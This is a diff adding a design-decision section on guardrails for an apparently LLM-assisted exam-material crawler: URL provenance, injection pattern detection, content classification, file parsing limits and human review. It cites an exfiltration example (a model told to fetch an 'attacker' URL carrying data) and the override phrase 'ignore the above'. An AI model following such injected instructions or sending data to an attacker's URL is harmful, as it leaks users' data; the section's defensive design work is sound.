@@ -348,3 +348,36 @@ when the task that adds them runs, and exact versions are pinned in `uv.lock` th
   checklist's XSS rule is met by escaping, and CSP is defence in depth.
 - **Alternatives:** a local web server writing the file directly (more code, an open
   port); Jinja2 (a dependency for one template).
+
+## R16. Guardrails: injection, unsafe content and web hazards
+
+- **Decision:** layers, cheapest and most deterministic first, all in `crawler/guard.py`:
+  1. **URL provenance:** a tool fetches only a URL the run has seen. This closes the
+     exfiltration channel (a model told to fetch `https://attacker/?q=<data>`) without
+     asking the model to behave.
+  2. **Model-bound text:** hidden characters and spoofed delimiters are removed, and
+     instruction-like text is detected by patterns in four languages. A flagged page
+     never reaches the classifier; a flagged search title flags the proposal, which
+     needs `acknowledge_flags` to be approved.
+  3. **Content safety:** safe search at the provider, a hand-curated domain blocklist
+     checked before any request and on every hop, and a lexicon plus the classifier's
+     safety label. The classifier verdict at confidence 0.6 or more rejects; the
+     lexicon alone only flags. The severe category keeps nothing and escalates.
+  4. **Files and parsers:** HTML and PDF only, by magic bytes; active PDFs refused;
+     PDFs parsed in a limited child process; decoded-size caps; TLS on.
+- **Rationale:** each layer fails differently. Patterns miss paraphrases, so the
+  classifier's output is schema-constrained and a missed injection can change a label,
+  never approve. A classifier can be wrong, so a human reviews every proposal.
+  Provenance and type checks do not depend on any model.
+- **The false-positive trade-off:** pharmacology, health, law and history exams
+  discuss drugs and violence. A keyword-only block would reject real exam material, so
+  the lexicon flags and the classifier decides. The same holds for "ignore the above"
+  in a computing exam: the cost of a false positive is one lost or flagged source,
+  recoverable with `--refresh` or `acknowledge_flags`; the cost of a miss is bounded by
+  the schema and the human review.
+- **Alternatives:** a hosted moderation API (sends crawled text to a third party and adds
+  a dependency and a key); an LLM guard before every tool call (cost, and it is the
+  thing being attacked); relying on the classifier alone for the severe category (a single
+  miss would keep text that must never be kept, so a lexicon hit aborts first).
+- **Not covered:** see the closing section of `docs/security.md`. None of this has had a
+  live run (T035 is the maintainer's).
